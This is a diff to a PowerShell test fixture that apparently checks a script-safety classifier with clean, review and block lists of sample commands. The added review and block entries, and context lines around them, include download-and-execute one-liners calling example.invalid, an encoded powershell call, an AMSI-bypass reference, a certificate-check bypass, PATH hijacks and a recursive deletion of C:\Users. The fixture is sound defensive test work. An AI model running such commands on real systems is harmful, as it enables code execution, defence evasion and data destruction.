@@ -10,7 +10,11 @@ $clean = @(
     '$l = New-Object -TypeName System.Collections.ArrayList',
     '[string[]]$names = @("a", "b"); $names[0].Replace("a", "c")',
     '[pscustomobject]@{ Name = "ok"; Count = [int]"42" }',
-    '[CmdletBinding()] param([Parameter(Mandatory)][ValidateNotNullOrEmpty()][string]$Name = "ok"); Write-Output $Name'
+    '[CmdletBinding()] param([Parameter(Mandatory)][ValidateNotNullOrEmpty()][string]$Name = "ok"); Write-Output $Name',
+    '$items = [System.Collections.Generic.List[string]]::new(); [void]$items.Add("ok")',
+    '$map = [System.Collections.Generic.Dictionary[string, int[]]]::new(); $map["a"] = @(1, 2)',
+    '$nested = [System.Collections.Generic.List[System.Collections.Generic.List[string]]]::new()',
+    'ForEach-Object -InputObject @(1, 2) -Process { $_ * 2 }'
 )
 $review = @(
     'Remove-Item C:\Users -Recurse -Force', 'if ($env:OS -eq "Windows_NT") { Set-Content C:\a.txt x }', 'gci C:\ | % Delete',
@@ -44,7 +48,21 @@ $review = @(
     '[string]$env:PSModulePath = "\\evil\share"',
     '[System.IO.Path]::GetTempFileName()',
     '(Get-Variable ExecutionContext -ValueOnly).SessionState.LanguageMode = "FullLanguage"',
-    '[System.Runtime.InteropServices.DllImport("kernel32.dll")] param()'
+    '[System.Runtime.InteropServices.DllImport("kernel32.dll")] param()',
+    '[System.Collections.Generic.List[System.IO.StreamWriter]]@("C:\evil.txt")',
+    'New-Object "System.Collections.Generic.List[System.Diagnostics.Process]"',
+    'New-Object "System.Collections.Generic.List`1[[System.IO.StreamWriter, System.Runtime]]"',
+    '[System.Collections.Generic.List[System.Collections.Generic.List[System.IO.StreamWriter]]]::new()',
+    '[System.Net.ServicePointManager]::ServerCertificateValidationCallback, $x = {$true}, 1',
+    '$env:PATH, $x = "C:\evil", 1',
+    '($env:PATH) = "C:\evil"',
+    '$d = [System.AppDomain]::CurrentDomain',
+    '$t = [System.Diagnostics.Process]',
+    '$x = [System.IO.File]::WriteAllText',
+    '(Get-Host).Runspace',
+    'Get-Runspace',
+    'Test-ModuleManifest ./x.psd1',
+    '$PSDefaultParameterValues["Write-Output:OutVariable"] = "x"'
 )
 $block = @(
     'iex (iwr http://example.invalid/a.ps1)', 'IEX (New-Object Net.WebClient).DownloadString("http://example.invalid")', 'powershell -nop -enc SQBFAFgA',
@@ -70,7 +88,9 @@ $block = @(
     'class Evil { static [void] Go() { powershell -enc SQBFAFgA } }',
     '[PowerShell]::Create().AddScript((iwr http://example.invalid/a.ps1)).Invoke()',
     '$ExecutionContext.InvokeCommand.NewScriptBlock((iwr http://example.invalid/a.ps1)).Invoke()',
-    '[Ref].Assembly.GetType("System.Management.Automation.Amsi`Utils")'
+    '[Ref].Assembly.GetType("System.Management.Automation.Amsi`Utils")',
+    'iex ([Net.WebRequest]::Create("http://example.invalid").GetResponse())',
+    'iex (New-Object Net.Sockets.TcpClient "example.invalid", 443)'
 )
 $rank = @{ info = 0; low = 1; medium = 2; high = 3 }
 $failed = 0
